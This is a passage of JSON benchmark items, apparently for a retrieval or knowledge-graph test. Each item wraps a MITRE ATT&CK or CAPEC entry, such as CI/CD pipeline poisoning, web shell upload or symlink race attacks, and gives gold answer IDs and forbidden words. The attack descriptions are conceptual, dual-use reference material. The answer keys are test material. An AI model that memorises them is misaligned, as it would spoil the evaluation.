+  "entry": "Entry type: Campaign\nName: CostaRicto\nIdentifier: C0004\nDescription: [CostaRicto](https://attack.mitre.org/campaigns/C0004) was a suspected hacker-for-hire cyber espionage campaign that targeted multiple industries worldwide, with a large number being financial institutions. [CostaRicto](https://attack.mitre.org/campaigns/C0004) actors targeted organizations in Europe, the Americas, Asia, Australia, and Africa, with a large concentration in South Asia (especially India, Bangladesh, and Singapore), using custom malware, open source tools, and a complex network of proxies and SSH tunnels.(Citation: BlackBerry CostaRicto November 2020)",
+  "forbidden": [
+   "C0004",
+   "CostaRicto",
+   "costaricto"
+  ],
+  "gold_ids": [
+   "T1005",
+   "T1046",
+   "T1105",
+   "T1133",
+   "T1572"
+  ],
+  "label": "Campaign",
+  "name": "CostaRicto",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "out",
+   "label": "Campaign",
+   "rel": "USES",
+   "target": "Technique"
+  }
+ },
+ {
+  "anchor": "T1213",
+  "anchor_storage": "T1213",
+  "base_id": "FR-4eb0e01be8",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Data from Information Repositories\nIdentifier: T1213\nDescription: Adversaries may leverage information repositories to mine valuable information. Information repositories are tools that allow for storage of information, typically to facilitate collaboration or information sharing between users, and can store a wide variety of data that may aid adversaries in further objectives, such as Credential Access, Lateral Movement, or Defense Evasion, or direct access to the target information. Adversaries may also abuse external sharing features to share sensitive documents with recipients outside of the organization (i.e., [Transfer Data to Cloud Account](https://attack.mitre.org/techniques/T1537)). The following is a brief list of example information that may hold potential value to an adversary and may also be found on an information repository: * Policies, procedures, and standards * Physical / logical network diagrams * System architecture diagrams * Technical system documentation * Testing / development credentials (i.e., [Unsecured Credentials](https://attack.mitre.org/techniques/T1552)) * Work / project schedules * Source code snippets * Links to network shares and other internal resources * Contact or other sensitive information about business pa",
+  "forbidden": [
+   "T1213",
+   "Data from Information Repositories",
+   "from",
+   "repositories"
+  ],
+  "gold_ids": [
+   "S1148",
+   "S1196"
+  ],
+  "label": "Technique",
+  "name": "Data from Information Repositories",
+  "shape": "hop",
+  "slot": {
+   "dataset": "attack",
+   "direction": "in",
+   "label": "Technique",
+   "rel": "USES",
+   "target": "Software"
+  }
+ },
+ {
+  "anchor": "G0137",
+  "anchor_storage": "G0137",
+  "base_id": "FR-fae2e64553",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: Ferocious Kitten\nIdentifier: G0137\nDescription: [Ferocious Kitten](https://attack.mitre.org/groups/G0137) is a threat group that has primarily targeted Persian-speaking individuals in Iran since at least 2015.(Citation: Kaspersky Ferocious Kitten Jun 2021)",
+  "forbidden": [
+   "G0137",
+   "Ferocious Kitten",
+   "ferocious",
+   "kitten"
+  ],
+  "gold_ids": [
+   "G0137"
+  ],
+  "label": "Group",
+  "name": "Ferocious Kitten",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "T1583.006",
+  "anchor_storage": "T1583.006",
+  "base_id": "FR-34857fe118",
+  "dataset": "attack",
+  "entry": "Entry type: SubTechnique\nName: Web Services\nIdentifier: T1583.006\nDescription: Adversaries may register for web services that can be used during targeting. A variety of popular websites exist for adversaries to register for a web-based service that can be abused during later stages of the adversary lifecycle, such as during Command and Control ([Web Service](https://attack.mitre.org/techniques/T1102)), [Exfiltration Over Web Service](https://attack.mitre.org/techniques/T1567), or [Phishing](https://attack.mitre.org/techniques/T1566). Using common services, such as those offered by Google, GitHub, or Twitter, makes it easier for adversaries to hide in expected noise.(Citation: FireEye APT29)(Citation: Hacker News GitHub Abuse 2024) By utilizing a web service, adversaries can make it difficult to physically tie back operations to them.",
+  "forbidden": [
+   "T1583.006",
+   "Web Services"
+  ],
+  "gold_ids": [
+   "T1583.006"
+  ],
+  "label": "SubTechnique",
+  "name": "Web Services",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "T1677",
+  "anchor_storage": "T1677",
+  "base_id": "FR-744cb6a158",
+  "dataset": "attack",
+  "entry": "Entry type: Technique\nName: Poisoned Pipeline Execution\nIdentifier: T1677\nDescription: Adversaries may manipulate continuous integration / continuous development (CI/CD) processes by injecting malicious code into the build process. There are several mechanisms for poisoning pipelines: * In a <b>Direct Pipeline Execution</b> scenario, the threat actor directly modifies the CI configuration file (e.g., `gitlab-ci.yml` in GitLab). They may include a command to exfiltrate credentials leveraged in the build process to a remote server, or to export them as a workflow artifact.(Citation: Unit 42 Palo Alto GitHub Actions Supply Chain Attack 2025)(Citation: OWASP CICD-SEC-4) * In an <b>Indirect Pipeline Execution</b> scenario, the threat actor injects malicious code into files referenced by the CI configuration file. These may include makefiles, scripts, unit tests, and linters.(Citation: OWASP CICD-SEC-4) * In a <b>Public Pipeline Execution</b> scenario, the threat actor does not have direct access to the repository but instead creates a malicious pull request from a fork that triggers a part of the CI/CD pipeline. For example, in GitHub Actions, the `pull_request_target` trigger allows workflows running from forked repositories to access secrets. If this trigger is combined",
+  "forbidden": [
+   "T1677",
+   "Poisoned Pipeline Execution",
+   "poisoned",
+   "pipeline"
+  ],
+  "gold_ids": [
+   "T1677"
+  ],
+  "label": "Technique",
+  "name": "Poisoned Pipeline Execution",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "AN0095",
+  "anchor_storage": "AN0095",
+  "base_id": "FR-33d62c82a1",
+  "dataset": "attack",
+  "entry": "Entry type: Analytic\nName: Analytic 0095\nIdentifier: AN0095\nDescription: Identifies adversary behavior that launches commands or invokes APIs to enumerate active processes (e.g., tasklist.exe, Get-Process, or CreateToolhelp32Snapshot). Detects execution combined with parent process lineage, network session context, or remote origin.",
+  "forbidden": [
+   "AN0095",
+   "Analytic 0095",
+   "0095"
+  ],
+  "gold_ids": [
+   "AN0095"
+  ],
+  "label": "Analytic",
+  "name": "Analytic 0095",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "C0036",
+  "anchor_storage": "C0036",
+  "base_id": "FR-9eb8c13bec",
+  "dataset": "attack",
+  "entry": "Entry type: Campaign\nName: Pikabot Distribution February 2024\nIdentifier: C0036\nDescription: [Pikabot](https://attack.mitre.org/software/S1145) was distributed in [Pikabot Distribution February 2024](https://attack.mitre.org/campaigns/C0036) using malicious emails with embedded links leading to malicious ZIP archives requiring user interaction for follow-on infection. The version of [Pikabot](https://attack.mitre.org/software/S1145) distributed featured significant changes over the 2023 variant, including reduced code complexity and simplified obfuscation mechanisms.(Citation: Elastic Pikabot 2024)(Citation: Zscaler Pikabot 2024)",
+  "forbidden": [
+   "C0036",
+   "Pikabot Distribution February 2024",
+   "pikabot",
+   "distribution"
+  ],
+  "gold_ids": [
+   "C0036"
+  ],
+  "label": "Campaign",
+  "name": "Pikabot Distribution February 2024",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "DC0104",
+  "anchor_storage": "DC0104",
+  "base_id": "FR-4a424ea5d9",
+  "dataset": "attack",
+  "entry": "Entry type: DataComponent\nName: Response Content\nIdentifier: DC0104\nDescription: Captured network traffic that provides details about responses received during an internet scan. This data includes both protocol header values (e.g., HTTP status codes, IP headers, or DNS response codes) and response body content (e.g., HTML, JSON, or raw data). Examples: - HTTP Scan: A web server responds to a probe with an HTTP 200 status code and an HTML body indicating the default page is accessible. - DNS Scan: A DNS server replies to a query with a resolved IP address for a domain, along with details like Time-To-Live (TTL) and authoritative information. - TCP Banner Grab: A service listening on a port (e.g., SSH or FTP) responds with a banner containing service name, version, or other metadata.",
+  "forbidden": [
+   "DC0104",
+   "Response Content"
+  ],
+  "gold_ids": [
+   "DC0104"
+  ],
+  "label": "DataComponent",
+  "name": "Response Content",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "G1040",
+  "anchor_storage": "G1040",
+  "base_id": "FR-8ddd456d91",
+  "dataset": "attack",
+  "entry": "Entry type: Group\nName: Play\nIdentifier: G1040\nDescription: [Play](https://attack.mitre.org/groups/G1040) is a ransomware group that has been active since at least 2022 deploying [Playcrypt](https://attack.mitre.org/software/S1162) ransomware against the business, government, critical infrastructure, healthcare, and media sectors in North America, South America, and Europe. [Play](https://attack.mitre.org/groups/G1040) actors employ a double-extortion model, encrypting systems after exfiltrating data, and are presumed by security researchers to operate as a closed group.(Citation: CISA Play Ransomware Advisory December 2023)(Citation: Trend Micro Ransomware Spotlight Play July 2023)",
+  "forbidden": [
+   "G1040",
+   "Play",
+   "play"
+  ],
+  "gold_ids": [
+   "G1040"
+  ],
+  "label": "Group",
+  "name": "Play",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "M1052",
+  "anchor_storage": "M1052",
+  "base_id": "FR-e4a11db05d",
+  "dataset": "attack",
+  "entry": "Entry type: Mitigation\nName: User Account Control\nIdentifier: M1052\nDescription: User Account Control (UAC) is a security feature in Microsoft Windows that prevents unauthorized changes to the operating system. UAC prompts users to confirm or provide administrator credentials when an action requires elevated privileges. Proper configuration of UAC reduces the risk of privilege escalation attacks. This mitigation can be implemented through the following measures: Enable UAC Globally: - Ensure UAC is enabled through Group Policy by setting `User Account Control: Run all administrators in Admin Approval Mode` to `Enabled`. Require Credential Prompt: - Use Group Policy to configure UAC to prompt for administrative credentials instead of just confirmation (`User Account Control: Behavior of the elevation prompt`). Restrict Built-in Administrator Account: Set `Admin Approval Mode` for the built-in Administrator account to `Enabled` in Group Policy. Secure the UAC Prompt: - Configure UAC prompts to display on the secure desktop (`User Account Control: Switch to the secure desktop when prompting for elevation`). Prevent UAC Bypass: - Block untrusted applications from triggering UAC prompts by configuring `User Account Control: Only elevate executables that are signed a",
+  "forbidden": [
+   "M1052",
+   "User Account Control"
+  ],
+  "gold_ids": [
+   "M1052"
+  ],
+  "label": "Mitigation",
+  "name": "User Account Control",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "S0119",
+  "anchor_storage": "S0119",
+  "base_id": "FR-de161b41c9",
+  "dataset": "attack",
+  "entry": "Entry type: Software\nName: Cachedump\nIdentifier: S0119\nDescription: [Cachedump](https://attack.mitre.org/software/S0119) is a publicly-available tool that program extracts cached password hashes from a system\u2019s registry. (Citation: Mandiant APT1)",
+  "forbidden": [
+   "S0119",
+   "Cachedump",
+   "cachedump"
+  ],
+  "gold_ids": [
+   "S0119"
+  ],
+  "label": "Software",
+  "name": "Cachedump",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "AN0834",
+  "anchor_storage": "AN0834",
+  "base_id": "FR-5978b2f8f0",
+  "dataset": "attack",
+  "entry": "Entry type: Analytic\nName: Analytic 0834\nIdentifier: AN0834\nDescription: Sequential behavioral chain of privilege escalation through permission modification: (1) Process creation of permission-modifying utilities (icacls, takeown, attrib, cacls), (2) Correlation with unusual user context or timing, (3) DACL modification events targeting sensitive files/directories, (4) Subsequent file access or modification attempts indicating successful privilege bypass",
+  "forbidden": [
+   "AN0834",
+   "Analytic 0834",
+   "0834"
+  ],
+  "gold_ids": [
+   "AN0834"
+  ],
+  "label": "Analytic",
+  "name": "Analytic 0834",
+  "shape": "describe",
+  "slot": null
+ },
+ {
+  "anchor": "CAPEC-648",
+  "anchor_storage": "capec:attack-pattern:648",
+  "base_id": "FR-aa3d9f93a7",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Collect Data from Screen Capture\nIdentifier: CAPEC-648\nDescription: An adversary gathers sensitive information by exploiting the system's screen capture functionality. Through screenshots, the adversary aims to see what happens on the screen over the course of an operation. The adversary can leverage information gathered in order to carry out further attacks.",
+  "forbidden": [
+   "CAPEC-648",
+   "Collect Data from Screen Capture",
+   "from",
+   "screen",
+   "capture",
+   "capec:attack-pattern:648"
+  ],
+  "gold_ids": [
+   "CAPEC-703"
+  ],
+  "label": "AttackPattern",
+  "name": "Collect Data from Screen Capture",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "IN_VIEW",
+   "target": "View"
+  }
+ },
+ {
+  "anchor": "CAPEC-615",
+  "anchor_storage": "capec:attack-pattern:615",
+  "base_id": "FR-d40ee0d068",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Evil Twin Wi-Fi Attack\nIdentifier: CAPEC-615\nDescription: Adversaries install Wi-Fi equipment that acts as a legitimate Wi-Fi network access point. When a device connects to this access point, Wi-Fi data traffic is intercepted, captured, and analyzed. This also allows the adversary to use \"adversary-in-the-middle\" (CAPEC-94) for all communications.",
+  "forbidden": [
+   "CAPEC-615",
+   "Evil Twin Wi-Fi Attack",
+   "evil",
+   "twin",
+   "capec:attack-pattern:615"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:615:consequence:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Evil Twin Wi-Fi Attack",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_CONSEQUENCE",
+   "target": "Consequence"
+  }
+ },
+ {
+  "anchor": "CAPEC-447",
+  "anchor_storage": "capec:attack-pattern:447",
+  "base_id": "FR-3c59eec8e1",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Design Alteration\nIdentifier: CAPEC-447\nDescription: An adversary modifies the design of a technology, product, or component to acheive a negative impact once the system is deployed. In this type of attack, the goal of the adversary is to modify the design of the system, prior to development starting, in such a way that the negative impact can be leveraged when the system is later deployed. Design alteration attacks differ from development alteration attacks in that design alteration attacks take place prior to development and which then may or may not be developed by the adverary. Design alteration attacks include modifying system designs to degrade system performance, cause unexpected states or errors, and general design changes that may lead to additional vulnerabilities. These attacks generally require insider access to modify design documents, but they may also be spoofed via web communications. The product is then developed and delivered to the user where the negative impact can be leveraged at a later time.",
+  "forbidden": [
+   "CAPEC-447",
+   "Design Alteration",
+   "capec:attack-pattern:447"
+  ],
+  "gold_ids": [
+   "CAPEC-684"
+  ],
+  "label": "AttackPattern",
+  "name": "Design Alteration",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "MEMBER_OF",
+   "target": "Category"
+  }
+ },
+ {
+  "anchor": "CAPEC-388",
+  "anchor_storage": "capec:attack-pattern:388",
+  "base_id": "FR-157528f3ad",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Application API Button Hijacking\nIdentifier: CAPEC-388\nDescription: An attacker manipulates either egress or ingress data from a client within an application framework in order to change the destination and/or content of buttons displayed to a user within API messages. Performing this attack allows the attacker to manipulate content in such a way as to produce messages or content that looks authentic but contains buttons that point to an attacker controlled destination.",
+  "forbidden": [
+   "CAPEC-388",
+   "Application API Button Hijacking",
+   "button",
+   "capec:attack-pattern:388"
+  ],
+  "gold_ids": [
+   "CWE-311",
+   "CWE-345",
+   "CWE-346",
+   "CWE-471",
+   "CWE-602"
+  ],
+  "label": "AttackPattern",
+  "name": "Application API Button Hijacking",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "EXPLOITS_WEAKNESS",
+   "target": "Weakness"
+  }
+ },
+ {
+  "anchor": "CAPEC-78",
+  "anchor_storage": "capec:attack-pattern:78",
+  "base_id": "FR-1f113103ce",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Using Escaped Slashes in Alternate Encoding\nIdentifier: CAPEC-78\nDescription: This attack targets the use of the backslash in alternate encoding. An adversary can provide a backslash as a leading character and causes a parser to believe that the next character is special. This is called an escape. By using that trick, the adversary tries to exploit alternate ways to encode the same character which leads to filter problems and opens avenues to attack.",
+  "forbidden": [
+   "CAPEC-78",
+   "Using Escaped Slashes in Alternate Encoding",
+   "escaped",
+   "slashes",
+   "capec:attack-pattern:78"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:78:indicator:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Using Escaped Slashes in Alternate Encoding",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_INDICATOR",
+   "target": "Indicator"
+  }
+ },
+ {
+  "anchor": "CAPEC-204",
+  "anchor_storage": "capec:attack-pattern:204",
+  "base_id": "FR-be45b1eca6",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Lifting Sensitive Data Embedded in Cache\nIdentifier: CAPEC-204\nDescription: An adversary examines a target application's cache, or a browser cache, for sensitive information. Many applications that communicate with remote entities or which perform intensive calculations utilize caches to improve efficiency. However, if the application computes or receives sensitive information and the cache is not appropriately protected, an attacker can browse the cache and retrieve this information. This can result in the disclosure of sensitive information.",
+  "forbidden": [
+   "CAPEC-204",
+   "Lifting Sensitive Data Embedded in Cache",
+   "lifting",
+   "cache",
+   "capec:attack-pattern:204"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:204:step:1",
+   "capec:attack-pattern:204:step:2",
+   "capec:attack-pattern:204:step:3"
+  ],
+  "label": "AttackPattern",
+  "name": "Lifting Sensitive Data Embedded in Cache",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_EXECUTION_STEP",
+   "target": "ExecutionStep"
+  }
+ },
+ {
+  "anchor": "CAPEC-663",
+  "anchor_storage": "capec:attack-pattern:663",
+  "base_id": "FR-f36c5bbf92",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Exploitation of Transient Instruction Execution\nIdentifier: CAPEC-663\nDescription: An adversary exploits a hardware design flaw in a CPU implementation of transient instruction execution to expose sensitive data and bypass/subvert access control over restricted resources. Typically, the adversary conducts a covert channel attack to target non-discarded microarchitectural changes caused by transient executions such as speculative execution, branch prediction, instruction pipelining, and/or out-of-order execution. The transient execution results in a series of instructions (gadgets) which construct covert channel and access/transfer the secret data.",
+  "forbidden": [
+   "CAPEC-663",
+   "Exploitation of Transient Instruction Execution",
+   "transient",
+   "instruction",
+   "capec:attack-pattern:663"
+  ],
+  "gold_ids": [
+   "CAPEC-696"
+  ],
+  "label": "AttackPattern",
+  "name": "Exploitation of Transient Instruction Execution",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "in",
+   "label": "AttackPattern",
+   "rel": "ChildOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-149",
+  "anchor_storage": "capec:attack-pattern:149",
+  "base_id": "FR-ad05d7fec7",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Explore for Predictable Temporary File Names\nIdentifier: CAPEC-149\nDescription: An attacker explores a target to identify the names and locations of predictable temporary files for the purpose of launching further attacks against the target. This involves analyzing naming conventions and storage locations of the temporary files created by a target application. If an attacker can predict the names of temporary files they can use this information to mount other attacks, such as information gathering and symlink attacks.",
+  "forbidden": [
+   "CAPEC-149",
+   "Explore for Predictable Temporary File Names",
+   "explore",
+   "for",
+   "predictable",
+   "capec:attack-pattern:149"
+  ],
+  "gold_ids": [
+   "CAPEC-155"
+  ],
+  "label": "AttackPattern",
+  "name": "Explore for Predictable Temporary File Names",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "CanPrecede",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-27",
+  "anchor_storage": "capec:attack-pattern:27",
+  "base_id": "FR-e567859723",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Leveraging Race Conditions via Symbolic Links\nIdentifier: CAPEC-27\nDescription: This attack leverages the use of symbolic links (Symlinks) in order to write to sensitive files. An attacker can create a Symlink link to a target file not otherwise accessible to them. When the privileged program tries to create a temporary file with the same name as the Symlink link, it will actually write to the target file pointed to by the attackers' Symlink link. If the attacker can insert malicious content in the temporary file they will be writing to the sensitive file by using the Symlink. The race occurs because the system checks if the temporary file exists, then creates the file. The attacker would typically create the Symlink during the interval between the check and the creation of the temporary file.",
+  "forbidden": [
+   "CAPEC-27",
+   "Leveraging Race Conditions via Symbolic Links",
+   "race",
+   "conditions",
+   "symbolic",
+   "capec:attack-pattern:27"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:27:skill:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Leveraging Race Conditions via Symbolic Links",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "REQUIRES_SKILL",
+   "target": "Skill"
+  }
+ },
+ {
+  "anchor": "CAPEC-650",
+  "anchor_storage": "capec:attack-pattern:650",
+  "base_id": "FR-6b4a203793",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Upload a Web Shell to a Web Server\nIdentifier: CAPEC-650\nDescription: By exploiting insufficient permissions, it is possible to upload a web shell to a web server in such a way that it can be executed remotely. This shell can have various capabilities, thereby acting as a \"gateway\" to the underlying web server. The shell might execute at the higher permission level of the web server, providing the ability the execute malicious code at elevated levels.",
+  "forbidden": [
+   "CAPEC-650",
+   "Upload a Web Shell to a Web Server",
+   "upload",
+   "capec:attack-pattern:650"
+  ],
+  "gold_ids": [
+   "capec:taxonomy:ATTACK:1505.003"
+  ],
+  "label": "AttackPattern",
+  "name": "Upload a Web Shell to a Web Server",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "MAPS_TO",
+   "target": "TaxonomyEntry"
+  }
+ },
+ {
+  "anchor": "CAPEC-499",
+  "anchor_storage": "capec:attack-pattern:499",
+  "base_id": "FR-ba1771ecf7",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Android Intent Intercept\nIdentifier: CAPEC-499\nDescription: An adversary, through a previously installed malicious application, intercepts messages from a trusted Android-based application in an attempt to achieve a variety of different objectives including denial of service, information disclosure, and data injection. An implicit intent sent from a trusted application can be received by any application that has declared an appropriate intent filter. If the intent is not protected by a permission that the malicious application lacks, then the attacker can gain access to the data contained within the intent. Further, the intent can be either blocked from reaching the intended destination, or modified and potentially forwarded along.",
+  "forbidden": [
+   "CAPEC-499",
+   "Android Intent Intercept",
+   "android",
+   "capec:attack-pattern:499"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:499:mitigation:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Android Intent Intercept",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_MITIGATION",
+   "target": "Mitigation"
+  }
+ },
+ {
+  "anchor": "CAPEC-673",
+  "anchor_storage": "capec:attack-pattern:673",
+  "base_id": "FR-3184291385",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Developer Signing Maliciously Altered Software\nIdentifier: CAPEC-673\nDescription: Software produced by a reputable developer is clandestinely infected with malicious code and then digitally signed by the unsuspecting developer, where the software has been altered via a compromised software development or build process prior to being signed. The receiver or user of the software has no reason to believe that it is anything but legitimate and proceeds to deploy it to organizational systems. This attack differs from CAPEC-206, since the developer is inadvertently signing malicious code they believe to be legitimate and which they are unware of any malicious modifications.",
+  "forbidden": [
+   "CAPEC-673",
+   "Developer Signing Maliciously Altered Software",
+   "developer",
+   "signing",
+   "capec:attack-pattern:673"
+  ],
+  "gold_ids": [
+   "capec:external-reference:REF-658",
+   "capec:external-reference:REF-659"
+  ],
+  "label": "AttackPattern",
+  "name": "Developer Signing Maliciously Altered Software",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_REFERENCE",
+   "target": "ExternalReference"
+  }
+ },
+ {
+  "anchor": "CAPEC-457",
+  "anchor_storage": "capec:attack-pattern:457",
+  "base_id": "FR-486e44bafe",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: USB Memory Attacks\nIdentifier: CAPEC-457\nDescription: An adversary loads malicious code onto a USB memory stick in order to infect any system which the device is plugged in to. USB drives present a significant security risk for business and government agencies. Given the ability to integrate wireless functionality into a USB stick, it is possible to design malware that not only steals confidential data, but sniffs the network, or monitor keystrokes, and then exfiltrates the stolen data off-site via a Wireless connection. Also, viruses can be transmitted via the USB interface without the specific use of a memory stick. The attacks from USB devices are often of such sophistication that experts conclude they are not the work of single individuals, but suggest state sponsorship. These attacks can be performed by an adversary with direct access to a target system or can be executed via means such as USB Drop Attacks.",
+  "forbidden": [
+   "CAPEC-457",
+   "USB Memory Attacks",
+   "usb",
+   "capec:attack-pattern:457"
+  ],
+  "gold_ids": [
+   "CAPEC-456"
+  ],
+  "label": "AttackPattern",
+  "name": "USB Memory Attacks",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "ChildOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-495",
+  "anchor_storage": "capec:attack-pattern:495",
+  "base_id": "FR-8377f78cb6",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: UDP Fragmentation\nIdentifier: CAPEC-495\nDescription: An attacker may execute a UDP Fragmentation attack against a target server in an attempt to consume resources such as bandwidth and CPU. IP fragmentation occurs when an IP datagram is larger than the MTU of the route the datagram has to traverse. Typically the attacker will use large UDP packets over 1500 bytes of data which forces fragmentation as ethernet MTU is 1500 bytes. This attack is a variation on a typical UDP flood but it enables more network bandwidth to be consumed with fewer packets. Additionally it has the potential to consume server CPU resources and fill memory buffers associated with the processing and reassembling of fragmented packets.",
+  "forbidden": [
+   "CAPEC-495",
+   "UDP Fragmentation",
+   "fragmentation",
+   "capec:attack-pattern:495"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:495:prerequisite:1"
+  ],
+  "label": "AttackPattern",
+  "name": "UDP Fragmentation",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_PREREQUISITE",
+   "target": "Prerequisite"
+  }
+ },
+ {
+  "anchor": "CAPEC-139",
+  "anchor_storage": "capec:attack-pattern:139",
+  "base_id": "FR-dd9c0c9a27",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Relative Path Traversal\nIdentifier: CAPEC-139\nDescription: An attacker exploits a weakness in input validation on the target by supplying a specially constructed path utilizing dot and slash characters for the purpose of obtaining access to arbitrary files or resources. An attacker modifies a known path on the target in order to reach material that is not available through intended channels. These attacks normally involve adding additional path separators (/ or \\) and/or dots (.), or encodings thereof, in various combinations in order to reach parent directories or entirely separate trees of the target's directory structure.",
+  "forbidden": [
+   "CAPEC-139",
+   "Relative Path Traversal",
+   "relative",
+   "traversal",
+   "capec:attack-pattern:139"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:139:example:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Relative Path Traversal",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "HAS_EXAMPLE",
+   "target": "Example"
+  }
+ },
+ {
+  "anchor": "CAPEC-8",
+  "anchor_storage": "capec:attack-pattern:8",
+  "base_id": "FR-9f4654f0dc",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Buffer Overflow in an API Call\nIdentifier: CAPEC-8\nDescription: This attack targets libraries or shared code modules which are vulnerable to buffer overflow attacks. An adversary who has knowledge of known vulnerable libraries or shared code can easily target software that makes use of these libraries. All clients that make use of the code library thus become vulnerable by association. This has a very broad effect on security across a system, usually affecting more than one software process.",
+  "forbidden": [
+   "CAPEC-8",
+   "Buffer Overflow in an API Call",
+   "capec:attack-pattern:8"
+  ],
+  "gold_ids": [
+   "CAPEC-46"
+  ],
+  "label": "AttackPattern",
+  "name": "Buffer Overflow in an API Call",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "in",
+   "label": "AttackPattern",
+   "rel": "PeerOf",
+   "target": "AttackPattern"
+  }
+ },
+ {
+  "anchor": "CAPEC-599",
+  "anchor_storage": "capec:attack-pattern:599",
+  "base_id": "FR-aacd5e7052",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Terrestrial Jamming\nIdentifier: CAPEC-599\nDescription: In this attack pattern, the adversary transmits disruptive signals in the direction of the target's consumer-level satellite dish (as opposed to the satellite itself). The transmission disruption occurs in a more targeted range. Portable terrestrial jammers have a range of 3-5 kilometers in urban areas and 20 kilometers in rural areas. This technique requires a terrestrial jammer that is more powerful than the frequencies sent from the satellite.",
+  "forbidden": [
+   "CAPEC-599",
+   "Terrestrial Jamming",
+   "terrestrial",
+   "jamming",
+   "capec:attack-pattern:599"
+  ],
+  "gold_ids": [
+   "capec:attack-pattern:599:resource:1"
+  ],
+  "label": "AttackPattern",
+  "name": "Terrestrial Jamming",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "out",
+   "label": "AttackPattern",
+   "rel": "REQUIRES_RESOURCE",
+   "target": "Resource"
+  }
+ },
+ {
+  "anchor": "CAPEC-10",
+  "anchor_storage": "capec:attack-pattern:10",
+  "base_id": "FR-9d6570bf75",
+  "dataset": "capec",
+  "entry": "Entry type: AttackPattern\nName: Buffer Overflow via Environment Variables\nIdentifier: CAPEC-10\nDescription: This attack pattern involves causing a buffer overflow through manipulation of environment variables. Once the adversary finds that they can modify an environment variable, they may try to overflow associated buffers. This attack leverages implicit trust often placed in environment variables.",
+  "forbidden": [
+   "CAPEC-10",
+   "Buffer Overflow via Environment Variables",
+   "capec:attack-pattern:10"
+  ],
+  "gold_ids": [
+   "CAPEC-69"
+  ],
+  "label": "AttackPattern",
+  "name": "Buffer Overflow via Environment Variables",
+  "shape": "hop",
+  "slot": {
+   "dataset": "capec",
+   "direction": "in",
+   "label": "AttackPattern",
+   "rel": "CanPrecede",
